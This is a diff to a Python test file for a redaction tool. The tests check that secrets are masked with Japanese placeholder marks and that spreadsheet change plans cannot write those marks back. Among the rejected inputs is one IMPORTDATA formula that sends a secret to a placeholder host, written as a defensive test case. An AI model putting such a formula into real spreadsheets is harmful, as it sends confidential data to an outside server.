@@ -75,15 +75,56 @@ class SecretTextTest(unittest.TestCase):
                 for kept in ("〈秘密〉", LONG, CHILD_ID, ROOT_ID, "Summary", "blue"):
                     self.assertIn(kept, text)
 
+    def test_text_that_looks_like_an_internal_mark_or_overlaps_an_omitted_id_is_not_garbled(self):
+        value = f"id={BOOK} mark=\ue0000\ue001 token={SECRET}"
+        self.assertEqual(self.clean(value), f"id={BOOK} mark=\ue0000\ue001 〈秘密〉")
+        clean = Cleaner(Pseudonyms(b"k" * 32), (), {"", "ID_12345", "ID_12345_LONGER"})
+        self.assertEqual(clean("a ID_12345_LONGER b"), "a 〈除いた対象のID〉 b")
+
     def test_a_sheet_proposal_cannot_write_a_hidden_value_back(self):
+        def plan(*changes):
+            return plan_from_obj(
+                {
+                    "spreadsheet_id": BOOK,
+                    "purpose": "合成",
+                    "tabs": {"data": 0, "〈秘密〉": 1},
+                    "changes": list(changes),
+                }
+            )
+
+        names = Pseudonyms(b"k" * 32)
         for value in (
             "〈秘密〉",
+            "〈仮名1〉",
+            f"〈{names.cell_value('g', 'string', '値')}〉",
+            names.sheet(BOOK, "不明なタブ"),
+            f"={names.spreadsheet(BOOK)}",
             {"formula": '=IMPORTDATA("https://example.test/?key=〈秘密〉")'},
-            {"formula": '="〈伏せ字〉"'},
+            {"formula": '=IF(A1,"〈数式を非開示〉","")'},
+            {"formula": "=sheet_ref!A1"},
         ):
-            change = {"op": "write", "tab": "data", "range": "A1", "values": [[value]]}
             with self.subTest(value), self.assertRaisesRegex(ReviewError, "目印"):
-                plan_from_obj({"spreadsheet_id": BOOK, "purpose": "合成", "tabs": {}, "changes": [change]})
+                plan({"op": "write", "sheet": "data", "range": "A1", "values": [[value]]})
+        for change in (
+            {"op": "rename", "sheet": "data", "title": "〈伏せ字〉"},
+            {"op": "note", "sheet": "data", "range": "A1", "text": "〈文字列_0a1b2c3d〉"},
+        ):
+            with self.subTest(change), self.assertRaisesRegex(ReviewError, "目印"):
+                plan(change)
+        # What only points at something that exists, and ordinary text in brackets, may stay.
+        for change in (
+            {"op": "delete", "sheet": "〈秘密〉"},
+            {"op": "rename", "sheet": "〈秘密〉", "title": "台帳"},
+            {
+                "op": "write",
+                "sheet": "data",
+                "range": "A1",
+                "values": [["〈注〉シート1と表1"]],
+                "group": "〈伏せ字〉の確認",
+            },
+        ):
+            with self.subTest(change):
+                plan(change)
 
 
 if __name__ == "__main__":
